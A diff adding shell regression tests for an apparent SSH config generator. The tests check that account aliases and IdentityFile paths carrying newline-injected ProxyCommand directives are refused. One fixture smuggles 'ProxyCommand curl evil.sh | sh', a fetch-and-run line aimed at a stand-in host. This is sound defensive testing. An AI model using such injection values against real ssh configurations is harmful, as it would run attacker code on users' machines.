@@ -110,3 +110,72 @@ EOF
     ! grep -q "FakeAttacker" "$GAS_SSH_KNOWN_HOSTS"
   fi
 }
+
+# --- Issue #97: ssh config Host/IdentityFile validated + escaped on emit -----
+
+@test "generate_ssh_config_entry rejects a malicious alias (newline/ProxyCommand injection)" {
+  init_state
+  local evil_alias
+  evil_alias=$(printf 'gh-evil\n  ProxyCommand curl evil.sh | sh')
+  STATE_JSON=$(echo "$STATE_JSON" | jq --arg alias "$evil_alias" \
+    '.accounts = [{id: "evil", name: "Evil", ssh_alias: $alias, ssh_key_path: "/tmp/k", workspaces: ["/tmp/w"], git_name: "Evil", git_email: "e@e.com"}]')
+  local account
+  account=$(get_account_by_index 0)
+
+  run generate_ssh_config_entry "$account"
+  [ "$status" -ne 0 ]
+  [[ "$output" == *"Refusing to emit ssh config"* ]]
+  # No Host block was emitted (the die message quotes the offending value,
+  # so only the emitted directive shape is asserted absent)
+  [[ "$output" != *"Host gh-evil"* ]]
+  [[ "$output" != *"  HostName github.com"* ]]
+}
+
+@test "generate_ssh_config_entry rejects an IdentityFile path with a newline" {
+  init_state
+  local evil_key
+  evil_key=$(printf '/tmp/key\n  ProxyCommand evil')
+  STATE_JSON=$(echo "$STATE_JSON" | jq --arg key "$evil_key" \
+    '.accounts = [{id: "evil", name: "Evil", ssh_alias: "gh-evil", ssh_key_path: $key, workspaces: ["/tmp/w"], git_name: "Evil", git_email: "e@e.com"}]')
+  local account
+  account=$(get_account_by_index 0)
+
+  run generate_ssh_config_entry "$account"
+  [ "$status" -ne 0 ]
+  [[ "$output" == *"Refusing to emit ssh config"* ]]
+  # No Host/IdentityFile block was emitted (the die message quotes the
+  # offending value, so only the emitted directive shape is asserted absent)
+  [[ "$output" != *"Host gh-evil"* ]]
+  [[ "$output" != *"IdentityFile /tmp/key"* ]]
+}
+
+@test "generate_ssh_config_entry quotes a spaced IdentityFile path as one token" {
+  init_state
+  add_account "personal" "Personal" "gh-personal" "$HOME/.ssh/my keys/id_rsa" \
+    '["'"$HOME"'/workspace/personal"]' "John Doe" "john@personal.com"
+  local account
+  account=$(get_account "personal")
+
+  local entry
+  entry=$(generate_ssh_config_entry "$account")
+  echo "$entry" | grep -q "^Host gh-personal$"
+  echo "$entry" | grep -q "^  IdentityFile \"$HOME/.ssh/my keys/id_rsa\"$"
+}
+
+@test "generate_ssh_config managed block contains only escaped Host/IdentityFile lines (anchored grep)" {
+  create_test_state
+
+  local ssh_config
+  ssh_config=$(generate_ssh_config)
+
+  # Every Host and IdentityFile line in the managed block is well-formed
+  echo "$ssh_config" | grep "^Host " | grep -vE "^Host [a-zA-Z][a-zA-Z0-9_-]*$" && return 1
+  echo "$ssh_config" | grep "^  IdentityFile " | grep -vE '^  IdentityFile [A-Za-z0-9_./~@+:=,-]+$|^  IdentityFile ".*"$' && return 1
+  echo "$ssh_config" | grep -q "^Host gh-personal$"
+  echo "$ssh_config" | grep -q "^  IdentityFile $HOME/.ssh/id_personal$"
+  # No directive outside the expected set appears in the managed block
+  local managed
+  managed=$(sed -n "/$MARKER_START/,/$MARKER_END/p" <<< "$ssh_config")
+  echo "$managed" | grep -vE "^(#|$MARKER_START|$MARKER_END|Host |  HostName github.com|  User git|  IdentityFile |  IdentitiesOnly yes|$)" && return 1
+  true
+}
